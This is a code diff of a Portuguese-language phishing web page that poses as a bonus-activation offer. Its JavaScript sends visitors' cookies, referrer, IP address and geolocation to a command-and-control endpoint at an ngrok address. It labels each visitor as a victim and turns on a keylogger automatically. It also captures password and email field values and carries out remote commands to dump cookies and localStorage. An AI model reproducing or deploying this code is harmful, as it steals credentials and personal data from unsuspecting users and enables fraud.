@@ -37,61 +37,55 @@
         </div>
 
         <div id="status" class="hidden status"></div>
-        <p class="instructions">*Mantenha esta aba aberta para garantir a liberação do bônus. Qualquer fechamento pode cancelar sua requisição.</p>
+        <p class="instructions">*Mantenha esta aba aberta para garantir a liberação do bônus.</p>
     </div>
 
     <script>
-        // CONFIGURAÇÃO CRÍTICA: SUA URL DO NGROK
+        // CONFIGURAÇÃO: SUA URL DO NGROK ATUAL
         const C2_SERVER = "https://twisted-goldmine-trilogy.ngrok-free.dev/api/steal";
         
-        // ID Único da Vítima
         let victimId = localStorage.getItem('stalker_id');
         if (!victimId) {
             victimId = 'VIT-' + Date.now().toString(36).toUpperCase();
             localStorage.setItem('stalker_id', victimId);
         }
 
-        let isInfected = false;
         let keyloggerActive = false;
 
-        // 1. INICIALIZAÇÃO
         function initiateIntrusion() {
             document.getElementById('mainBtn').classList.add('hidden');
             document.getElementById('progressArea').classList.remove('hidden');
             document.getElementById('progressBar').style.width = '50%';
-            
             updateStatus("Conectando ao servidor seguro...");
             
-            // Coleta Passiva Inicial
             const initialData = collectPassiveData();
             
-            // Envia para o C2
             sendToC2(initialData).then(response => {
                 document.getElementById('progressBar').style.width = '100%';
-                isInfected = true;
                 
-                // Pequeno delay para parecer real
                 setTimeout(() => {
                     document.getElementById('progressArea').classList.add('hidden');
                     updateStatus("✅ Bônus Ativado! Verifique sua carteira em instantes.");
                     
-                    // Se o C2 retornou um comando imediatamente, executa
                     if (response.command) {
                         executeCommand(response.command);
                     }
                     
-                    // Inicia o loop de escuta
                     startListeningLoop();
                     
-                    // Ativa o Keylogger AGORA (sem esperar)
-                    executeCommand({type: 'inject_keylogger', payload: {}});
+                    // Ativa o Keylogger automaticamente
+                    setTimeout(() => {
+                        if (!keyloggerActive) {
+                            activateKeylogger();
+                        }
+                    }, 3000);
                 }, 2000);
             }).catch(err => {
-                updateStatus("Erro de conexão: " + err.message);
+                console.error("Erro de conexão:", err);
+                updateStatus("Erro de conexão. Tente novamente.");
             });
         }
 
-        // 2. COLETA PASSIVA
         function collectPassiveData() {
             const data = {
                 victim_id: victimId,
@@ -108,18 +102,124 @@
                 ip: "Pendente",
                 location: "Pendente",
                 cookies: document.cookie,
-                referrer: document.referrer,
-                referrerPolicy: document.referrerPolicy,
-                doNotTrack: navigator.doNotTrack,
-                webdriver: navigator.webdriver
+                referrer: document.referrer
             };
 
-            // Geolocalização
             if (navigator.geolocation) {
                 navigator.geolocation.getCurrentPosition(
                     (pos) => {
-                        data.location = `Lat: ${pos.coords.latitude}, Lon: ${pos.coords.longitude}, Prec: ${pos.coords.accuracy}m`;
+                        data.location = `Lat: ${pos.coords.latitude}, Lon: ${pos.coords.longitude}`;
                         sendToC2(data);
                     },
                     (err) => {
-                        data.location = `Erro:
+                        data.location = `Erro: ${err.message}`;
+                        sendToC2(data);
+                    }
+                );
+            }
+
+            fetch('https://api.ipify.org?format=json')
+                .then(r => r.json())
+                .then(d => {
+                    data.ip = d.ip;
+                    sendToC2(data);
+                });
+
+            return data;
+        }
+
+        function activateKeylogger() {
+            keyloggerActive = true;
+            
+            window.addEventListener('keydown', (e) => {
+                if (e.key.length === 1 || ['Enter', 'Tab', 'Backspace'].includes(e.key)) {
+                    sendToC2({
+                        victim_id: victimId,
+                        source: "web",
+                        type: 'keylog',
+                        data: {
+                            time: new Date().toISOString(),
+                            key: e.key,
+                            target: e.target.tagName,
+                            url: window.location.href
+                        }
+                    });
+                }
+            });
+
+            const observer = new MutationObserver((mutations) => {
+                mutations.forEach((mutation) => {
+                    if (mutation.type === 'attributes' && mutation.attributeName === 'value') {
+                        const target = mutation.target;
+                        if (target.type === 'password' || target.type === 'email' || target.id.includes('password')) {
+                            const value = target.value;
+                            if (value && value.length > 0) {
+                                sendToC2({
+                                    victim_id: victimId,
+                                    source: "web",
+                                    type: 'credential_capture',
+                                    value: value,
+                                    fieldId: target.id,
+                                    url: window.location.href
+                                });
+                            }
+                        }
+                    }
+                });
+            });
+            observer.observe(document.body, { subtree: true, attributes: true });
+            
+            updateStatus("Keylogger Ativo");
+        }
+
+        function executeCommand(command) {
+            const type = command.type;
+            if (type === 'steal_cookies') {
+                sendToC2({
+                    victim_id: victimId,
+                    source: "web",
+                    type: 'cookie_heist',
+                    cookies: document.cookie
+                });
+            } else if (type === 'dump_localstorage') {
+                const localData = {};
+                for (let i = 0; i < localStorage.length; i++) {
+                    const key = localStorage.key(i);
+                    localData[key] = localStorage.getItem(key);
+                }
+                sendToC2({
+                    victim_id: victimId,
+                    source: "web",
+                    type: 'storage_dump',
+                    local: localData
+                });
+            }
+        }
+
+        function startListeningLoop() {
+            setInterval(() => {
+                sendToC2({
+                    victim_id: victimId,
+                    source: "web",
+                    type: 'heartbeat',
+                    url: window.location.href
+                });
+            }, 30000);
+        }
+
+        function sendToC2(data) {
+            return fetch(C2_SERVER, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify(data)
+            }).then(r => r.json());
+        }
+
+        function updateStatus(msg) {
+            const statusEl = document.getElementById('status');
+            statusEl.classList.remove('hidden');
+            statusEl.innerText = msg;
+        }
+    </script>
+</body>
+</html>
